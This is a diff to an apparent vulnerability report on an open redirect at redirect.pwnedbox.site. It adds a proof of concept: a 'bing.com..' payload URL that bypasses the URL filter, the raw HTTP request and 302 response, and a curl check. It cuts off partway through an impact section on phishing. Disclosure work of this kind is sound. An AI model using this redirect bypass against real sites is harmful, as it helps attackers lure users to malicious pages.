@@ -19,21 +19,30 @@ While the application implements basic validation to restrict arbitrary external
 4. Observe that the server responds with `HTTP/2 302 Found` (`Location: https://bing.com..`) and automatically redirects the browser to `bing.com`.
 
 ## POC (Proof of Concept)
-**1. Visit DevPulse and click an outbound article link on https://redirect.pwnedbox.site/**
+### Payload URL for https://redirect.pwnedbox.site/
+```text
+https://redirect[.]pwnedbox.site/?url=https://bing.com..
+```
 
-*(Paste your GitHub screenshot here)*
+### HTTP Request
+```http
+GET /?url=https://bing.com.. HTTP/2
+Host: redirect[.]pwnedbox.site
+User-Agent: Mozilla/5.0
+Accept: text/html,application/xhtml+xml
+```
 
-**2. Intercept the `GET /?url=` redirect request in Burp Suite**
+### HTTP Response
+```http
+HTTP/2 302 Found
+Content-Type: text/html; charset=UTF-8
+Location: https://bing.com..
+```
 
-*(Paste your GitHub screenshot here)*
-
-**3. Bypass the URL validation filter using `https://bing.com..` (`302 Found`)**
-
-*(Paste your GitHub screenshot here)*
-
-**4. Observe the browser automatically redirecting to the external domain (`bing.com`)**
-
-*(Paste your GitHub screenshot here)*
+### cURL Verification
+```bash
+curl -i "https://redirect[.]pwnedbox.site/?url=https://bing.com.."
+```
 
 ## Impact
 An attacker can craft a malicious link using the trusted `https://redirect[.]pwnedbox.site/` domain and trick users into clicking it to redirect them seamlessly to an attacker-controlled website. Successful exploitation allows an attacker to:
